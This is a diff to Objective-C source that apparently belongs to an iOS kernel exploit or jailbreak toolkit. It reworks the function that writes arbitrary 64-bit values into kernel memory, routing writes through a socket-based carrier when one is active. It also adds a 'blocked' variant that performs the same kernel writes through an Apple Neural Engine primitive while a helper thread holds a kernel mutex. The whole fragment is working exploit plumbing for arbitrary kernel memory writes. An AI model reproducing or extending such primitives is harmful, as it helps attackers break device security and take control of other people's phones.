@@ -152,14 +152,42 @@ int krw_kwrite64_exact(uint64_t address, uint64_t value) {
             return KRWAPISetError(KRWStatusNotReady,
                                   @"kwrite64_exact before krw_init");
         }
-        // Cyanide: exact writes deliberately bypass the stable-socket carrier.
-        // That carrier performs a baseline read and per-chunk read-back, which
-        // is exactly what this API must avoid for blocked helper/TRO state.
-        // The worker's ownerless-mutex handoff hung in that readback path.
+        if ([context isStableSocketCarrierActive]) {
+            return krw_kwritebuf(address, &value, sizeof(value));
+        }
         NSError *error = nil;
         if (![context write64ExactAtAddress:address value:value error:&error]) {
             return KRWAPISetError(KRWStatusPrimitiveFailed,
                 [NSString stringWithFormat:@"kwrite64_exact %@ failed: %@",
+                    KRWHex64(address),
+                    error.localizedDescription ?: context.lastError]);
+        }
+        KRWAPIClearError();
+        return KRWStatusOK;
+    } @finally {
+        [lock unlock];
+    }
+}
+
+int krw_kwrite64_exact_blocked(uint64_t address, uint64_t value) {
+    NSRecursiveLock *lock = KRWAPILock();
+    [lock lock];
+    @try {
+        KRWContext *context = KRWAPIContext();
+        if (!context.primitiveActive) {
+            return KRWAPISetError(KRWStatusNotReady,
+                                  @"blocked kwrite64_exact before krw_init");
+        }
+        // The socket carrier reads the old value and reads every write back.
+        // That cannot run while the TRO helper owns the target's kernel stack
+        // or mutex; the worker's ownerless-mutex handoff hung in that path.
+        // These blocked writes keep the ANE exact store that already waits
+        // for its hardware completion window.
+        NSError *error = nil;
+        if (![context write64ExactAtAddress:address value:value error:&error]) {
+            return KRWAPISetError(KRWStatusPrimitiveFailed,
+                [NSString stringWithFormat:
+                    @"blocked kwrite64_exact %@ failed: %@",
                     KRWHex64(address),
                     error.localizedDescription ?: context.lastError]);
         }
